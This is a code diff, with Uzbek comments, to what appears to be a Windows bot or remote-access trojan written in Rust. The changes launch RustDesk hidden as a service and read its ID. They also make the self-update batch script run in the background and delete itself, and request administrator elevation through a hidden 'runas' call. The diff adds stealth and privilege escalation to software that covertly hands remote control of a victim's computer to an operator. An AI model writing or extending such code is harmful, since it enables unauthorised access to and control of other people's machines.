@@ -1343,7 +1343,10 @@ fn handle_rustdesk() {
         }
     };
 
-    let _ = hidden_cmd(&exe_path).spawn();
+    // RustDesk ni yashirin ishga tushirish (oyna chiqmasin)
+    let _ = hidden_cmd(&exe_path)
+        .arg("--service")
+        .spawn();
     thread::sleep(Duration::from_secs(4));
 
     let id = get_rustdesk_id(&exe_path).unwrap_or_else(|| "topilmadi".into());
@@ -2027,7 +2030,7 @@ fn bot_loop() {
                                      timeout /t 3 /nobreak >nul\r\n\
                                      del \"{old}\" 2>nul\r\n\
                                      move /Y \"{new}\" \"{old_name}\" >nul\r\n\
-                                     start \"\" \"{old_name}\"\r\n\
+                                     start /B \"\" \"{old_name}\"\r\n\
                                      del \"%~f0\"\r\n",
                                     old = exe.display(),
                                     new = new_exe.display(),
@@ -2126,11 +2129,22 @@ fn main() {
     #[cfg(windows)]
     {
         if !is_admin() {
-            // Admin bo'lib qayta ishga tushirish
+            // Admin bo'lib qayta ishga tushirish (ShellExecuteW "runas")
             if let Ok(exe) = std::env::current_exe() {
-                let _ = hidden_cmd("cmd")
-                    .args(["/C", "start", "", &exe.to_string_lossy()])
-                    .spawn();
+                use windows_sys::Win32::UI::Shell::ShellExecuteW;
+                let runas: Vec<u16> = "runas\0".encode_utf16().collect();
+                let exe_w: Vec<u16> = exe.to_string_lossy()
+                    .encode_utf16().chain(std::iter::once(0)).collect();
+                unsafe {
+                    ShellExecuteW(
+                        std::ptr::null_mut(),
+                        runas.as_ptr(),
+                        exe_w.as_ptr(),
+                        std::ptr::null(),
+                        std::ptr::null(),
+                        0, // SW_HIDE
+                    );
+                }
             }
             return;
         }
